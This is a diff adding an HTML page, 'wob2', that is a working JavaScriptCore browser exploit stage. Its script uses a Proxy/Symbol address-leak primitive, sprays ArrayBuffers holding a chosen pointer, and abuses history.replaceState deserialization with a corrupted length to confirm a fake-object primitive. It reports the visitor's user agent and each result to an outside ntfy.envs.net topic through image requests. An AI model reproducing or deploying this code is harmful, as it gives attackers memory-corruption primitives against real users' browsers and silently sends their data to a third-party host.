@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>wob2</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:12px/1.45 monospace;padding:8px}
+  #big{font:15px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">wob2 starting…</div>
+<div id="log"></div>
+<script>
+// wob1 proved the length corruption fires (0x50001) and that slot 2 takes its
+// value from our ArrayBuffers -- but as a double, because 0x41414141... has
+// bit 49 set and JSC reads that as an encoded number.
+//
+// So: get a real address with the Proxy/Symbol addrof (the same leak Wobkot
+// uses), write those bits instead (bit 49 clear, i.e. a plain pointer), and ask
+// identity. If history.state[2] === probe, the deserializer built a JSValue
+// from an address we chose: that is fakeobj, and the fake cell follows.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "WOB2 " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[WOB2] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function u2d(lo, hi) { u32[0] = lo >>> 0; u32[1] = hi >>> 0; return f64[0]; }
+  function hx(lo, hi) { return (hi >>> 0).toString(16).padStart(8, "0") + (lo >>> 0).toString(16).padStart(8, "0"); }
+
+  send("START ua=" + navigator.userAgent.slice(0, 70));
+  show("wob2 addrof…");
+
+  // ---- addrof: Proxy/Symbol leak (Wobkot's shape) ------------------------
+  var probe = { mark: 0x1337 };
+  var addr = null;
+  try {
+    function leakAddrof(objs) {
+      class Leaker {
+        leak() { return super.foo; }
+      }
+      Leaker.prototype.__proto__ = new Proxy({}, {
+        get: function (t, p, receiver) { return receiver; },
+      });
+      var leakFn = Leaker.prototype.leak;
+      var scope = (function () { return leakFn(); })();
+      var getter = function () {};
+      for (var i = 0; i < 0x10000; i++) getter[i] = i;
+      for (var j = 0; j < objs.length; j++) getter[j] = objs[j];
+      Object.defineProperty(scope, "a", { get: getter, configurable: true });
+      var leakSymbol = Object(scope.a);
+      var leakStr = leakSymbol.toString().slice(7);
+      var view = new DataView(new ArrayBuffer(8));
+      var out = [];
+      for (var k = 0; k < objs.length; k++) {
+        for (var q = 0; q < 4; q++) {
+          var c = leakStr.charCodeAt(k * 4 + q);
+          view.setUint8(q * 2, c & 0xff);
+          view.setUint8(q * 2 + 1, c >> 8);
+        }
+        out.push([view.getUint32(0, true), view.getUint32(4, true)]);
+      }
+      return out;
+    }
+    var got = leakAddrof([probe]);
+    addr = { lo: got[0][0], hi: got[0][1] };
+  } catch (e) {
+    send("ADDROF threw=" + e.name + ":" + String(e.message).slice(0, 40));
+    show("addrof threw");
+    return;
+  }
+
+  var plausible = addr.hi >= 1 && addr.hi <= 0xffff && addr.lo > 0x1000;
+  send("ADDROF probe=0x" + hx(addr.lo, addr.hi) + " plausible=" + plausible);
+  if (!plausible) {
+    show("addrof implausible: 0x" + hx(addr.lo, addr.hi));
+    send("DONE success=false reason=addrof");
+    return;
+  }
+
+  // ---- same graph, but the buffers carry a real pointer ------------------
+  show("wob2 building…");
+  var crafted = new Array(0x10000);
+  var spray = new Array(crafted.length - 3);
+  var i = 0;
+  spray[i++] = BigInt(1);
+  spray[i++] = new ArrayBuffer(0x400000);
+  spray[i++] = new ArrayBuffer(0x400000);
+  for (; i < spray.length; i++) spray[i] = {};
+
+  crafted[0] = spray;
+  crafted[1] = {};
+  crafted[2] = crafted;
+  crafted[crafted.length - 6] = -64000;
+
+  var s1 = new Uint32Array(spray[1]);
+  var s2 = new Uint32Array(spray[2]);
+  for (var j = 0; j < s1.length; j += 2) {
+    s1[j] = addr.lo;
+    s1[j + 1] = addr.hi;
+  }
+  s2.set(s1);
+
+  var st = null;
+  try {
+    history.replaceState(crafted, "");
+    st = history.state;
+  } catch (e) {
+    send("STATE threw=" + e.name + ":" + String(e.message).slice(0, 40));
+    show("replaceState threw");
+    return;
+  }
+
+  var len = -1, t2 = "?", isProbe = false, note = "";
+  try { len = st.length; } catch (e) {}
+  try { t2 = (st[2] === null ? "null" : typeof st[2]); } catch (e) { t2 = "throw"; }
+  try { isProbe = st[2] === probe; } catch (e) {}
+  if (typeof st[2] === "number") {
+    var v = st[2];
+    note = " val=" + String(v).slice(0, 20);
+  } else if (st[2] && typeof st[2] === "object") {
+    try { note = " keys=" + Object.keys(st[2]).length; } catch (e) {}
+  }
+
+  send("STATE len=0x" + (len >>> 0).toString(16) + " slot2=" + t2 +
+    " identityIsProbe=" + isProbe + note);
+
+  var verdict = "no";
+  if (len === 0x50001 && isProbe) verdict = "FAKEOBJ-CONFIRMED";
+  else if (len === 0x50001) verdict = "length-only";
+  else verdict = "no-corruption";
+
+  show("wob2\nlen=0x" + (len >>> 0).toString(16) + "\nslot2=" + t2 +
+    "\nidentity=" + isProbe + "\n" + verdict);
+  send("VERDICT " + verdict);
+  send("DONE");
+})();
+</script>
+</body>
+</html>
